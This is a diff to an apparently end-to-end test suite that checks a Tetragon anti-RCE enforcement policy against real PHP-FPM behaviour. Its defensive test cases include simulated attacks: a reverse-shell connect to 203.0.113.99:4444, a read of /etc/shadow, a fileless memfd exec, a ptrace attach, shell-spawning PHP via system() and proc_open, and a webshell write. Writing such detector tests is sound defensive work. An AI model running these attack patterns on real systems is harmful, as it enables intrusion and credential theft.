@@ -219,7 +219,7 @@ grpc_endpoint = "unix:///var/run/tetragon/tetragon.sock"
                     ])
                     run_cmd(["tetra", "tracingpolicy", "add", str(pol_path)])
                     run_cmd([str(worker), "-c", 'import subprocess; subprocess.run(["/bin/sh","-c","true"], check=True)'])
-                    run_cmd([str(worker), "-c", 'import os; fd=os.memfd_create("e2e_det"); os.close(fd)'])
+                    run_cmd([str(worker), "-c", 'import os; os.setuid(65534); fd=os.memfd_create("e2e_det"); os.close(fd)'])
                     run_cmd([str(worker), "-c", f'open("{uploads}/det.php","w").write("x")'])
                     time.sleep(1.5)
                     det_trips = int(daemon.metric_sum("haldir_tetragon_trips_total"))
@@ -237,16 +237,20 @@ grpc_endpoint = "unix:///var/run/tetragon/tetragon.sock"
                     ])
                     run_cmd(["tetra", "tracingpolicy", "add", str(pol_path)])
 
-                    # Benign operation -> exit 0 (0% FP)
-                    benign = run_cmd([str(worker), "-c", f'open("{app}/index.php").read(); open("{uploads}/ok.jpg","wb").write(b"J")'])
+                    # Benign operation (including php-fpm8.4-style startup memfd_create + master slowlog ptrace) -> exit 0 (0% FP)
+                    benign = run_cmd([
+                        str(worker), "-c",
+                        f'import os; fd=os.memfd_create("opcache_jit"); os.close(fd); '
+                        f'open("{app}/index.php").read(); open("{uploads}/ok.jpg","wb").write(b"J")',
+                    ])
                     assert benign.returncode == 0
 
                     exploits = [
                         ("rce_sh", 'import os; os.execv("/bin/sh", ["/bin/sh", "-c", "echo PWN"])'),
-                        ("memfd", 'import os; os.memfd_create("e2e_enf")'),
+                        ("memfd_exec", 'import os; fd=os.memfd_create("e2e_elf"); os.write(fd, open("/bin/true","rb").read()); os.execv(f"/proc/self/fd/{fd}", ["elf"])'),
                         ("webshell", f'open("{uploads}/evil.php","w").write("<?php ?>")'),
                         ("shadow", 'open("/etc/shadow").read(16)'),
-                        ("ptrace", f'import ctypes; ctypes.CDLL(None).ptrace(16, {dummy.pid}, 0, 0)'),
+                        ("ptrace", f'import ctypes, os; os.setuid(65534); ctypes.CDLL(None).ptrace(16, {dummy.pid}, 0, 0)'),
                         ("revshell", 'import socket; s=socket.socket(); s.settimeout(2); s.connect(("203.0.113.99", 4444))'),
                     ]
                     for label, code in exploits:
@@ -267,6 +271,140 @@ grpc_endpoint = "unix:///var/run/tetragon/tetragon.sock"
             run_cmd(["tetra", "tracingpolicy", "delete", "haldir-anti-rce-enforce"], check=False)
 
     runner.case("D11", "Cilium Tetragon v1.8.0 Anti-RCE (unmodified emit-rce-policy detect + 6/6 SIGKILL)", test_tetragon_detect_and_enforce_sigkill)
+
+    def _fcgi_record(rec_type: int, req_id: int, content: bytes) -> bytes:
+        pad = (8 - (len(content) % 8)) % 8
+        return struct.pack("!BBHHBB", 1, rec_type, req_id, len(content), pad, 0) + content + (b"\x00" * pad)
+
+    def _fcgi_nv(name: str, value: str) -> bytes:
+        nb, vb = name.encode(), value.encode()
+        def enc_len(n: int) -> bytes:
+            return bytes([n]) if n < 128 else struct.pack("!I", n | 0x80000000)
+        return enc_len(len(nb)) + enc_len(len(vb)) + nb + vb
+
+    def _fcgi_exec_php(sock_path: str, script_path: str, timeout: float = 8.0) -> bytes:
+        params = b"".join([
+            _fcgi_nv("SCRIPT_FILENAME", script_path),
+            _fcgi_nv("REQUEST_METHOD", "GET"),
+            _fcgi_nv("QUERY_STRING", ""),
+            _fcgi_nv("SERVER_PROTOCOL", "HTTP/1.1"),
+            _fcgi_nv("GATEWAY_INTERFACE", "CGI/1.1"),
+        ])
+        payload = (
+            _fcgi_record(1, 1, struct.pack("!HBBBBBB", 1, 0, 0, 0, 0, 0, 0))
+            + _fcgi_record(4, 1, params)
+            + _fcgi_record(4, 1, b"")
+            + _fcgi_record(5, 1, b"")
+        )
+        out = bytearray()
+        with socket.socket(socket.AF_UNIX, socket.SOCK_STREAM) as s:
+            s.settimeout(timeout)
+            s.connect(sock_path)
+            s.sendall(payload)
+            buf = bytearray()
+            while True:
+                try:
+                    chunk = s.recv(4096)
+                except (ConnectionResetError, BrokenPipeError, socket.timeout):
+                    break
+                if not chunk:
+                    break
+                buf.extend(chunk)
+                while len(buf) >= 8:
+                    _, rtype, _, clen, plen, _ = struct.unpack("!BBHHBB", buf[:8])
+                    total = 8 + clen + plen
+                    if len(buf) < total:
+                        break
+                    if rtype == 6:
+                        out.extend(buf[8:8 + clen])
+                    del buf[:total]
+                    if rtype == 3:
+                        return bytes(out)
+        return bytes(out)
+
+    def test_real_php_fpm_lifecycle_slowlog_and_rce_soak() -> str:
+        _ensure_tetragon_running()
+        # Install real Debian 13 php-fpm (PHP 8.4) to test the exact production PHP-FPM lifecycle
+        if not list(Path("/usr/sbin").glob("php-fpm*")):
+            run_cmd(["bash", "-c", "DEBIAN_FRONTEND=noninteractive apt-get update -qq && apt-get install -y -qq --no-install-recommends php-fpm"], timeout=120.0)
+        fpm_bins = sorted(Path("/usr/sbin").glob("php-fpm*"))
+        assert fpm_bins, "php-fpm binary not found after install"
+        fpm_bin = str(fpm_bins[-1])
+        ver = Path(fpm_bin).name.replace("php-fpm", "")
+        svc = f"php{ver}-fpm"
+        sock_path = f"/run/php/php{ver}-fpm.sock"
+        pool_conf = Path(f"/etc/php/{ver}/fpm/pool.d/www.conf")
+        slowlog = Path(f"/tmp/haldir-e2e-php{ver}-slow.log")
+        uploads = Path("/tmp/haldir-e2e-php-uploads")
+        webroot = Path("/tmp/haldir-e2e-php-app")
+        for p in (uploads, webroot):
+            p.mkdir(parents=True, exist_ok=True)
+            os.chmod(p, 0o777)
+        slowlog.unlink(missing_ok=True)
+        orig_pool = pool_conf.read_text()
+        try:
+            # Configure request_slowlog_timeout = 1s (forces real master __x64_sys_ptrace!)
+            pool_conf.write_text(orig_pool + f"\nrequest_slowlog_timeout = 1s\nslowlog = {slowlog}\n")
+            run_cmd(["systemctl", "restart", svc])
+
+            # Emit & load unmodified `haldir tetragon emit-rce-policy --mode enforce`
+            run_cmd(["tetra", "tracingpolicy", "delete", "haldir-anti-rce"], check=False)
+            run_cmd(["tetra", "tracingpolicy", "delete", "haldir-anti-rce-enforce"], check=False)
+            pol_path = Path("/tmp/haldir-e2e-php-enforce.yaml")
+            run_cmd([
+                HALDIR_BIN, "tetragon", "emit-rce-policy",
+                "--mode", "enforce",
+                "--app-dir", str(uploads),
+                "--output", str(pol_path),
+            ])
+            run_cmd(["tetra", "tracingpolicy", "add", str(pol_path)])
+
+            # 1. 5 consecutive real `php-fpm` restarts under enforce (proves sys_memfd_create startup NEVER kills master!)
+            for i in range(5):
+                run_cmd(["systemctl", "restart", svc])
+                st = run_cmd(["systemctl", "is-active", svc]).stdout.strip()
+                assert st == "active", f"{svc} failed on restart #{i+1}: {st}"
+
+            master_pid_before = int(run_cmd(["systemctl", "show", "-p", "MainPID", "--value", svc]).stdout.strip())
+            assert master_pid_before > 1
+
+            # 2. Trigger real `request_slowlog_timeout = 1s` -> php-fpm master invokes __x64_sys_ptrace!
+            (webroot / "slow.php").write_text("<?php usleep(1500000); echo 'SLOW_OK'; ?>")
+            slow_out = _fcgi_exec_php(sock_path, str(webroot / "slow.php"))
+            assert b"SLOW_OK" in slow_out, f"slow.php failed: {slow_out!r}"
+            time.sleep(0.3)
+            master_pid_after_slow = int(run_cmd(["systemctl", "show", "-p", "MainPID", "--value", svc]).stdout.strip())
+            assert master_pid_after_slow == master_pid_before, f"php-fpm master died on slowlog ptrace! ({master_pid_before} -> {master_pid_after_slow})"
+            assert slowlog.exists() and slowlog.stat().st_size > 0, "php-fpm slowlog was not written"
+
+            # 3. 40-request benign WordPress-style soak (0% FP)
+            (webroot / "benign.php").write_text(
+                f"<?php file_put_contents('{uploads}/ok.jpg', 'JPG'); echo 'BENIGN_OK_' . strlen(file_get_contents('{webroot}/benign.php')); ?>"
+            )
+            for i in range(40):
+                out = _fcgi_exec_php(sock_path, str(webroot / "benign.php"))
+                assert b"BENIGN_OK_" in out, f"benign soak req #{i+1} failed: {out!r}"
+
+            # 4. Real www-data PHP 0-day RCE exploit kills (shell, direct proc_open symlinked /usr/bin/python3, webshell write)
+            (webroot / "rce_sh.php").write_text("<?php system('/bin/sh -c \"echo PWNED_SH\"'); echo 'SURVIVED_SH'; ?>")
+            (webroot / "rce_py.php").write_text("<?php $p = proc_open(['/usr/bin/python3', '-c', 'print(123)'], [1=>['pipe','w']], $pipes); if ($p) { echo stream_get_contents($pipes[1]); proc_close($p); } echo 'SURVIVED_PY'; ?>")
+            (webroot / "rce_ws.php").write_text(f"<?php file_put_contents('{uploads}/evil.php', '<?php ?>'); echo 'SURVIVED_WS'; ?>")
+            for name, marker in [("rce_sh.php", b"SURVIVED_SH"), ("rce_py.php", b"SURVIVED_PY"), ("rce_ws.php", b"SURVIVED_WS")]:
+                rce_out = _fcgi_exec_php(sock_path, str(webroot / name))
+                assert marker not in rce_out and b"PWNED_SH" not in rce_out, f"{name} was NOT killed by Tetragon! out={rce_out!r}"
+
+            # 5. Master PID is STILL alive and immediately serves benign traffic after killing all 3 RCE workers!
+            master_pid_final = int(run_cmd(["systemctl", "show", "-p", "MainPID", "--value", svc]).stdout.strip())
+            assert master_pid_final == master_pid_before, f"php-fpm master restarted during worker RCE kills! ({master_pid_before} -> {master_pid_final})"
+            post_out = _fcgi_exec_php(sock_path, str(webroot / "benign.php"))
+            assert b"BENIGN_OK_" in post_out, f"post-attack benign check failed: {post_out!r}"
+            return f"real {svc} ({fpm_bin}): 5/5 restarts alive, slowlog ptrace survived (PID={master_pid_before}), 40/40 benign OK, 3/3 www-data RCE workers SIGKILLed"
+        finally:
+            run_cmd(["tetra", "tracingpolicy", "delete", "haldir-anti-rce-enforce"], check=False)
+            pool_conf.write_text(orig_pool)
+            run_cmd(["systemctl", "restart", svc], check=False)
+
+    runner.case("D11", "Real PHP-FPM 8.4 Lifecycle + Slowlog ptrace + 40-req Benign Soak + 3/3 www-data RCE SIGKILL", test_real_php_fpm_lifecycle_slowlog_and_rce_soak)
 
 
 def run_d12_xdp_ebpf_veth(runner: SuiteRunner) -> None:
